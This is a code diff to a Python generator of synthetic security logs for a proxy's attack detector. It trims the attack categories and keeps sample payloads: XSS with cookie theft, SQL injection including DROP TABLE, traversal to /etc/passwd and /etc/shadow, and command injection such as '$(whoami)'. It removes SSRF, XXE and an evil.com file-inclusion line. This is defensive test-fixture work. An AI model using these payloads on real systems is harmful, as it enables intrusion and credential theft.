@@ -15,18 +15,9 @@ DB_CONFIG = {
     "database": "security_logs",
 }
 
-# Sample data for generating realistic logs
-ATTACK_TYPES = [
-    "XSS",
-    "SQLi",
-    "Brute Force",
-    "Directory Traversal",
-    "Command Injection",
-    "File Inclusion",
-    "CSRF",
-    "SSRF",
-    "XML Injection",
-]
+# Sample data for generating realistic logs.
+# Only the attack types the proxy's Detector reports, under the same labels.
+ATTACK_TYPES = ["SQL Injection", "XSS", "RCE", "Path Traversal"]
 
 HTTP_METHODS = ["GET", "POST", "PUT", "DELETE", "OPTIONS", "HEAD"]
 
@@ -71,47 +62,22 @@ def get_attack_payload(attack_type):
             "<svg onload='eval(atob(\"YWxlcnQoZG9jdW1lbnQuY29va2llKQ==\"))'>",
             "javascript:alert(document.domain)",
         ]
-    elif attack_type == "SQLi":
+    elif attack_type == "SQL Injection":
         payloads = [
             "' OR 1=1 --",
             "admin' --",
             "'; DROP TABLE users; --",
             "1' UNION SELECT username,password FROM users --",
         ]
-    elif attack_type == "Brute Force":
-        # For brute force, we'll just use common usernames
-        payloads = ["admin", "administrator", "root", "user", "test"]
-    elif attack_type == "Directory Traversal":
+    elif attack_type == "Path Traversal":
         payloads = [
             "../../../etc/passwd",
             "..\\..\\..\\windows\\system.ini",
             "....//....//....//etc/shadow",
             "/var/www/html/../../etc/passwd",
         ]
-    elif attack_type == "Command Injection":
+    elif attack_type == "RCE":
         payloads = ["| cat /etc/passwd", "; ls -la", "& ipconfig", "$(whoami)"]
-    elif attack_type == "File Inclusion":
-        payloads = [
-            "/etc/passwd",
-            "http://evil.com/malware.php",
-            "C:\\Windows\\system.ini",
-            "php://filter/convert.base64-encode/resource=index.php",
-        ]
-    elif attack_type == "CSRF":
-        payloads = ["csrf_token=invalid", "missing_token", "expired_token"]
-    elif attack_type == "SSRF":
-        payloads = [
-            "http://localhost/admin",
-            "http://127.0.0.1/config",
-            "http://169.254.169.254/latest/meta-data/",
-            "file:///etc/passwd",
-        ]
-    elif attack_type == "XML Injection":
-        payloads = [
-            '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>',
-            "<![CDATA[<]]>script<![CDATA[>]]>alert(1)<![CDATA[<]]>/script<![CDATA[>]]>",
-            '<?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [<!ELEMENT foo ANY ><!ENTITY xxe SYSTEM "file:///etc/passwd" >]><foo>&xxe;</foo>',
-        ]
     else:
         payloads = ["suspicious_payload"]
 
